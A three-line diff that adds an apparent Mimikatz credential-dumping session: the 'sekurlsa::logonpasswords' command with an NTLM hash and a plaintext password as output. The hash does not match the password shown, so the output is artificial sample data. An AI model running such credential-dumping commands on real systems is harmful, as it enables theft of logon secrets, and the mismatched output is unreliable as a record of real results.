@@ -1,0 +1,3 @@
+mimikatz # sekurlsa::logonpasswords
+NTLM: 8846f7eaee8fb117ad06bdd830b7586c
+Password: Sup3rS3cret!
